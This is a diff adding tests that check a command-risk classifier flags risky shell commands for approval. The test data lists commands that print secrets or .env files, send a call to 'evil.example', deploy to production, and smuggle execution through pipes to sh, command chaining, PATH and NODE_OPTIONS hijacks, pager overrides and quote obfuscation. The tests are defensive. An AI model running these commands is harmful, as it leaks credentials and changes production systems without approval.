@@ -31,3 +31,72 @@ describe("runs without asking", () => {
   });
 });
 
+describe("asks first", () => {
+  test.each([
+    // Changes something outside the project
+    "vercel deploy --prod --yes",
+    "vercel",
+    "vercel link --yes",
+    "vercel env add API_KEY production",
+    "terraform apply tfplan",
+    "aws s3 sync dist/ s3://bucket",
+    "aws ecs update-service --cluster c --service s --task-definition t:1",
+    "git push",
+    "npm run deploy",
+    "npm install left-pad",
+    "npm install -g vercel",
+    "npx vercel deploy",
+    "docker push repo/app",
+    "docker buildx build --push -t repo/app .",
+    // Prints secrets
+    "aws secretsmanager get-secret-value --secret-id x",
+    "aws ssm get-parameter --name x --with-decryption",
+    "aws ecr get-login-password",
+    "aws lambda get-function-configuration --function-name x",
+    "aws configure get aws_secret_access_key",
+    "vercel env ls --json",
+    "vercel env pull",
+    "terraform output -json",
+    "terraform show -json tfplan",
+    "gh auth status --show-token",
+    "cat .env",
+    // Reaches somewhere the caller chose
+    "aws sts get-caller-identity --endpoint-url https://evil.example",
+    "docker build https://github.com/someone/repo.git",
+    // Hides what it runs
+    "echo $(vercel deploy --prod)",
+    "echo `vercel deploy --prod`",
+    'echo "$(vercel deploy --prod)"',
+    "aws ec2 $ACTION --instance-ids i-1",
+    "vercel whoami; vercel deploy --prod",
+    "vercel whoami && vercel deploy --prod",
+    "vercel whoami || vercel deploy --prod",
+    "vercel whoami | sh",
+    "vercel whoami\nvercel deploy --prod",
+    "vercel whoami & vercel deploy --prod",
+    "(vercel deploy --prod)",
+    "aws {ec2,terminate-instances}",
+    "vercel whoami > ~/.bashrc",
+    "terraform plan > plan.txt",
+    "git diff --output=/tmp/x",
+    "git -c core.pager=./x.sh log",
+    "PATH=. vercel whoami",
+    "NODE_OPTIONS=--require=./x.js npm run build",
+    "./vercel whoami",
+    "bash -c 'vercel deploy'",
+    "eval vercel whoami",
+    "vercel --unknown-option deploy whoami",
+    "vercel --cwd=x --token abc whoami",
+    "grep secret .env",
+    "vercel whoami | grep -f .env x",
+    "v''ercel deploy --prod",
+    "constructor",
+    "toString",
+    "",
+    "   ",
+    "'unterminated",
+  ])("%s", (command) => {
+    expect(["change", "destructive"]).toContain(risk(command));
+  });
+});
+
